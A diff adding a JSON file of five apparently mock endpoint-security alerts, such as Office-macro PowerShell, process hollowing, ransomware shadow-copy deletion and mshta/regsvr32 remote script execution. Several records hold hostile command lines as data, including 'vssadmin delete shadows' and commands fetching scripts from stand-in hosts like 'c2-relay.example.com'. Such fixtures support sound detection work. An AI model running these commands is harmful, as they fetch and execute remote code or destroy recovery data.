@@ -1,0 +1,258 @@
+[
+  {
+    "action": "blocked",
+    "application": "WINWORD.EXE",
+    "applicationPath": "C:\\Program Files\\Microsoft Office\\root\\Office16\\WINWORD.EXE",
+    "attackModule": "Office macro payload",
+    "attackSeverity": "High",
+    "classification": "Fileless",
+    "subClassification": "Office macro",
+    "description": "Suspicious Office child process prevented before payload execution",
+    "detectionName": "Office macro PowerShell chain",
+    "detectionDescription": "Office document spawned encoded PowerShell that attempted remote payload retrieval",
+    "engine": "Script Prevention",
+    "filePath": "C:\\Users\\jsmith\\Downloads\\invoice.docm",
+    "hostname": "WS-PC01",
+    "id": "morph-demo-1001",
+    "mitreClassification": {
+      "tactics": [
+        "Execution"
+      ],
+      "techniques": [
+        "T1059.001",
+        "T1204.002"
+      ]
+    },
+    "name": "Exploit Prevention Alert",
+    "numberOfAttacks": 1,
+    "operatingSystem": "Windows 11 Enterprise 10.0.22631",
+    "parentProcessCommandLine": "WINWORD.EXE /n invoice.docm",
+    "parentProcessSignature": "Microsoft Corporation",
+    "path": [
+      "WINWORD.EXE",
+      "powershell.exe"
+    ],
+    "processCommandLine": "powershell.exe -ExecutionPolicy Bypass -EncodedCommand SQBFAFgA...",
+    "processCommandLineArgs": [
+      "-ExecutionPolicy",
+      "Bypass",
+      "-EncodedCommand"
+    ],
+    "processSignature": "Microsoft Corporation",
+    "protectorId": "prot-001",
+    "defenderId": "def-1001",
+    "reviewStatus": "Unreviewed",
+    "signature": "Behavioral prevention",
+    "threatModule": "Office",
+    "threatSubType": "Encoded command",
+    "threatType": "Prevention",
+    "url": [
+      "http://suspicious-domain.xyz/a.hta"
+    ],
+    "user": "jsmith@contoso.com",
+    "metadataProtectorVersion": "7.2.1"
+  },
+  {
+    "action": "prevented",
+    "application": "rundll32.exe",
+    "applicationPath": "C:\\Windows\\System32\\rundll32.exe",
+    "attackModule": "payload.dll",
+    "attackSeverity": "Critical",
+    "classification": "Malware",
+    "subClassification": "Process Hollowing",
+    "description": "Memory injection attempt blocked",
+    "detectionName": "Rundll32 process hollowing",
+    "detectionDescription": "Unsigned DLL attempted injection through rundll32",
+    "engine": "Memory Scanner",
+    "filePath": "C:\\Windows\\Temp\\payload.dll",
+    "hostname": "WS-PC02",
+    "id": "morph-demo-1002",
+    "mitreClassification": {
+      "tactics": [
+        "Defense Evasion"
+      ],
+      "techniques": [
+        "T1055",
+        "T1218.011"
+      ]
+    },
+    "name": "Prevention Event",
+    "numberOfAttacks": 3,
+    "operatingSystem": "Windows 10 Enterprise 10.0.19045",
+    "parentProcessCommandLine": "C:\\Windows\\Explorer.EXE",
+    "parentProcessSignature": "Microsoft Corporation",
+    "path": [
+      "explorer.exe",
+      "rundll32.exe",
+      "payload.dll"
+    ],
+    "processCommandLine": "rundll32.exe payload.dll,DllMain",
+    "processCommandLineArgs": [
+      "payload.dll",
+      "DllMain"
+    ],
+    "processSignature": "Unsigned",
+    "protectorId": "prot-002",
+    "defenderId": "def-1002",
+    "reviewStatus": "True Positive",
+    "signature": "Exploit technique",
+    "threatModule": "ntdll.dll",
+    "threatSubType": "Injection",
+    "threatType": "Prevention",
+    "user": "agarcia@contoso.com",
+    "metadataProtectorVersion": "7.2.1"
+  },
+  {
+    "action": "blocked",
+    "application": "powershell.exe",
+    "applicationPath": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+    "attackModule": "ransomware behavior",
+    "attackSeverity": "Critical",
+    "classification": "Ransomware",
+    "subClassification": "Encryption",
+    "description": "Ransomware-like file encryption behavior was prevented",
+    "detectionName": "Ransomware file encryption burst",
+    "detectionDescription": "Mass file modification and shadow copy deletion behavior",
+    "engine": "Anti-Ransomware",
+    "hostname": "WS-PC03",
+    "id": "morph-demo-1003",
+    "mitreClassification": {
+      "tactics": [
+        "Impact"
+      ],
+      "techniques": [
+        "T1486",
+        "T1490"
+      ]
+    },
+    "name": "Ransomware Behavior Detected",
+    "numberOfAttacks": 42,
+    "operatingSystem": "Windows 11 Enterprise 10.0.22631",
+    "parentProcessCommandLine": "powershell.exe -NoProfile",
+    "parentProcessSignature": "Microsoft Corporation",
+    "path": [
+      "powershell.exe",
+      "vssadmin.exe"
+    ],
+    "processCommandLine": "vssadmin.exe delete shadows /all /quiet",
+    "processCommandLineArgs": [
+      "delete",
+      "shadows",
+      "/all",
+      "/quiet"
+    ],
+    "processSignature": "Microsoft Corporation",
+    "protectorId": "prot-003",
+    "defenderId": "def-1003",
+    "reviewStatus": "Unreviewed",
+    "signature": "Ransomware behavior",
+    "threatModule": "filesystem",
+    "threatSubType": "Ransomware",
+    "threatType": "Prevention",
+    "user": "mwilson@contoso.com",
+    "metadataProtectorVersion": "7.2.1"
+  },
+  {
+    "action": "blocked",
+    "application": "mshta.exe",
+    "applicationPath": "C:\\Windows\\System32\\mshta.exe",
+    "attackModule": "remote script",
+    "attackSeverity": "High",
+    "classification": "Fileless",
+    "subClassification": "LOLBIN",
+    "description": "Remote HTA execution prevented",
+    "detectionName": "Mshta remote script execution",
+    "detectionDescription": "Mshta attempted to execute remote script content",
+    "engine": "Script Prevention",
+    "hostname": "WS-LAPTOP03",
+    "id": "morph-demo-1004",
+    "mitreClassification": {
+      "tactics": [
+        "Defense Evasion",
+        "Execution"
+      ],
+      "techniques": [
+        "T1218.005"
+      ]
+    },
+    "name": "Fileless Attack",
+    "numberOfAttacks": 2,
+    "operatingSystem": "Windows 11 Enterprise 10.0.22631",
+    "parentProcessCommandLine": "cmd.exe /c start mshta.exe",
+    "parentProcessSignature": "Microsoft Corporation",
+    "path": [
+      "cmd.exe",
+      "mshta.exe"
+    ],
+    "processCommandLine": "mshta.exe http://suspicious-domain.xyz/a.hta",
+    "processCommandLineArgs": [
+      "http://suspicious-domain.xyz/a.hta"
+    ],
+    "processSignature": "Microsoft Corporation",
+    "protectorId": "prot-004",
+    "defenderId": "def-1004",
+    "reviewStatus": "Unreviewed",
+    "signature": "Behavioral prevention",
+    "threatModule": "mshta.exe",
+    "threatSubType": "Remote HTA",
+    "threatType": "Detection",
+    "url": [
+      "http://suspicious-domain.xyz/a.hta"
+    ],
+    "user": "admin@contoso.com",
+    "metadataProtectorVersion": "7.1.5"
+  },
+  {
+    "action": "blocked",
+    "application": "regsvr32.exe",
+    "applicationPath": "C:\\Windows\\System32\\regsvr32.exe",
+    "attackModule": "remote scriptlet",
+    "attackSeverity": "High",
+    "classification": "Fileless",
+    "subClassification": "LOLBIN",
+    "description": "Regsvr32 remote scriptlet execution prevented",
+    "detectionName": "Regsvr32 scriptlet execution",
+    "detectionDescription": "Regsvr32 attempted to fetch and execute remote scriptlet",
+    "engine": "Script Prevention",
+    "hostname": "SRV-WEB01",
+    "id": "morph-demo-1005",
+    "mitreClassification": {
+      "tactics": [
+        "Defense Evasion"
+      ],
+      "techniques": [
+        "T1218.010"
+      ]
+    },
+    "name": "Fileless Attack",
+    "numberOfAttacks": 5,
+    "operatingSystem": "Windows Server 2022 10.0.20348",
+    "parentProcessCommandLine": "cmd.exe /c start",
+    "parentProcessSignature": "Microsoft Corporation",
+    "path": [
+      "cmd.exe",
+      "regsvr32.exe"
+    ],
+    "processCommandLine": "regsvr32.exe /s /n /u /i:http://c2-relay.example.com/scrobj.sct scrobj.dll",
+    "processCommandLineArgs": [
+      "/s",
+      "/n",
+      "/u",
+      "/i:http://c2-relay.example.com/scrobj.sct",
+      "scrobj.dll"
+    ],
+    "processSignature": "Microsoft Corporation",
+    "protectorId": "prot-005",
+    "defenderId": "def-1005",
+    "reviewStatus": "True Positive",
+    "signature": "Behavioral prevention",
+    "threatModule": "regsvr32.exe",
+    "threatSubType": "Remote scriptlet",
+    "threatType": "Prevention",
+    "url": [
+      "http://c2-relay.example.com/scrobj.sct"
+    ],
+    "user": "svc_web@contoso.com",
+    "metadataProtectorVersion": "7.2.1"
+  }
+]
